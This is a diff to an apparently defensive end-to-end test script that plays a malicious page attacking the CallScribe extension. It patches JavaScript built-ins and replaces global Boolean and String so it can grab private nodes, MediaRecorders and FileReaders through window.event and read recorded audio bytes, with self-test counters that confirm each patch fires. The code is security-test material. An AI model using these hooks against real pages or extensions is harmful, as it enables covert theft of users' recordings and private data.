@@ -12,8 +12,9 @@
 // and dispatches forged open/message events (real captions_v2 frames) on data channels.
 // atk.hooked lists the patches installed and atk.selfTest counts each one firing on the
 // attacker's own objects, so the e2e can tell "nothing caught" from "patch never ran".
-// Route "window.event" (SEC-01): patched Map/Set/Array/Promise/timer built-ins read window.event;
-// one called from inside a CallScribe MAIN-world listener on the private node would get that node.
+// Route "window.event" (SEC-01): patched Map/Set/Array/Promise/timer built-ins and replaced global
+// Boolean/String read window.event; one called from inside a CallScribe MAIN-world listener gets
+// the private node, CallScribe's MediaRecorder or its FileReader (or is handed them as arguments).
 // Against the code of commit 2c8662b (before the fix) these routes worked: the Task 1
 // re-review (task-1-rereview-1) ran this attacker against that copy and every check failed.
 ;(function () {
@@ -36,6 +37,7 @@
     gateForced: 0, // CallScribe gain changes the attacker turned into "open" (gain 1)
     dcReads: 0, // data-channel labels/states/message data read by someone else through patched getters
     dcForged: 0, // forged open/message events dispatched on data channels CallScribe taps
+    evObjects: 0, // CallScribe MediaRecorders/FileReaders obtained through window.event or a replaced global's arguments
     hooked: [], // object-level patches installed
     selfTest: {}, // patch -> times it fired on the attacker's own objects (proves it is live)
     errors: [],
@@ -363,21 +365,40 @@
   setTimeout(selfTest, 0)
 
   // --- window.event (SEC-01): while a CallScribe MAIN-world listener runs, the page world's
-  // window.event is the event being dispatched, and its target is the private node. Any
-  // built-in below that such a listener calls synchronously hands it over.
+  // window.event is the event being dispatched; its target is the private node, or CallScribe's
+  // MediaRecorder / FileReader. Any built-in below that such a listener calls synchronously hands
+  // it over. Boolean and String are replaced as globals; a replaced global also gets its arguments.
+  // Every patch registers as "window.event <name>" and must fire in the self-test.
   ;(function () {
     const selfNode = document.createElement("span") // the attacker's own node, for the self-test
     const stolen = [] // private nodes obtained
+    const isMedia = (t) => { try { return t instanceof MediaRecorder || t instanceof FileReader } catch { return false } }
+    const resultOf = Object.getOwnPropertyDescriptor(FileReader.prototype, "result").get
+    // A MediaRecorder or FileReader the attacker didn't make: count it and use it.
+    const takeObject = (t) => {
+      if (mineObj.has(t)) { live("window.event recorder/reader target", true); return }
+      if (self) return
+      atk.evObjects++
+      try {
+        if (t instanceof MediaRecorder) catchRecorder(t)
+        else {
+          const r = resultOf.call(t)
+          if (r && r.byteLength) atk.audioBytes += r.byteLength
+        }
+      } catch {}
+    }
     let inGrab = false
-    const grab = () => {
+    const grab = (name, args) => {
       if (inGrab) return
       inGrab = true
       try {
+        if (args) for (let i = 0; i < args.length; i++) if (isMedia(args[i])) takeObject(args[i])
         const ev = window.event
         if (!ev || typeof ev.type !== "string") return
-        if (ev.target === selfNode) { live("window.event", true); return }
-        if (self || !/^__callscribe/.test(ev.type)) return
+        if (ev.target === selfNode) { live("window.event " + name, true); return }
         const t = ev.target
+        if (isMedia(t)) return takeObject(t)
+        if (self || !/^__callscribe/.test(ev.type)) return
         if (!t || t === window || t === document || t === mine) return
         atk.nodes++
         if (stolen.indexOf(t) >= 0) return
@@ -389,35 +410,68 @@
         inGrab = false
       }
     }
-    const wrapAll = (proto, keys) => {
-      for (const key of keys) P(proto, key, (orig) => function () { grab(); return orig.apply(this, arguments) })
+    const installed = (name) => atk.hooked.push("window.event " + name)
+    const wrapAll = (C, keys) => {
+      for (const key of keys) {
+        const name = C.name + "." + key
+        P(C.prototype, key, (orig) => function () { grab(name, arguments); return orig.apply(this, arguments) })
+        installed(name)
+      }
+    }
+    const wrapGlobal = (holder, key, name) => {
+      const orig = holder[key]
+      const w = function () {
+        grab(name, arguments)
+        return new.target ? Reflect.construct(orig, arguments, new.target) : orig.apply(this, arguments)
+      }
+      if (orig.prototype) w.prototype = orig.prototype
+      holder[key] = w
+      installed(name)
     }
     try {
-      wrapAll(Map.prototype, ["forEach", "get", "set", "has", "delete"])
-      wrapAll(Set.prototype, ["forEach", "add", "has", "delete"])
-      wrapAll(Array.prototype, ["forEach", "push"])
-      wrapAll(Promise.prototype, ["then"])
+      wrapAll(Map, ["forEach", "get", "set", "has", "delete"])
+      wrapAll(Set, ["forEach", "add", "has", "delete"])
+      wrapAll(Array, ["forEach", "push"])
+      wrapAll(Promise, ["then"])
       const NativePromise = Promise
       Object.defineProperty(Promise.prototype, "constructor", {
         configurable: true,
-        get() { grab(); return NativePromise },
+        get() { grab("Promise.constructor"); return NativePromise },
         set(v) { Object.defineProperty(this, "constructor", { value: v, writable: true, enumerable: false, configurable: true }) },
       })
-      for (const key of ["setTimeout", "clearTimeout"]) {
-        const orig = window[key]
-        window[key] = function () { grab(); return orig.apply(this, arguments) }
-      }
-      const now = performance.now
-      performance.now = function () { grab(); return now.apply(this, arguments) }
-      atk.hooked.push("window.event")
+      installed("Promise.constructor")
+      for (const key of ["setTimeout", "clearTimeout", "Boolean", "String"]) wrapGlobal(window, key, key)
+      wrapGlobal(performance, "now", "performance.now")
+      installed("recorder/reader target")
     } catch (e) {
       atk.errors.push("window.event hooks: " + e)
     }
-    // Self-test: the attacker's own event on its own node, with a listener calling a patched built-in.
-    selfNode.addEventListener("__atk_window_event", () => new Map().forEach(() => {}))
+    // Self-test: the attacker's own event on its own node, with a listener calling every patch;
+    // then events on its own recorder and reader, with a listener calling a replaced global.
+    selfNode.addEventListener("__atk_window_event", () => {
+      const m = new Map([[1, 1]])
+      m.forEach(() => {}); m.get(1); m.set(2, 2); m.has(1); m.delete(2)
+      const st = new Set([1])
+      st.forEach(() => {}); st.add(2); st.has(1); st.delete(2)
+      const a = [1]
+      a.forEach(() => {}); a.push(2)
+      Promise.resolve().then(() => {}) // also reads the species constructor
+      clearTimeout(setTimeout(() => {}, 0))
+      performance.now()
+      Boolean(1)
+      String(1)
+    })
     self++
     try {
       selfNode.dispatchEvent(new CustomEvent("__atk_window_event"))
+      const ownReader = new FileReader()
+      mineObj.add(ownReader)
+      const objs = [ownReader]
+      try { const r = new MediaRecorder(new MediaStream()); mineObj.add(r); objs.push(r) } catch (e) { atk.errors.push("window.event recorder: " + e) }
+      for (const o of objs) {
+        nativeAdd.call(o, "__atk_window_event", () => Boolean(1))
+        o.dispatchEvent(new Event("__atk_window_event"))
+      }
     } finally {
       self--
     }
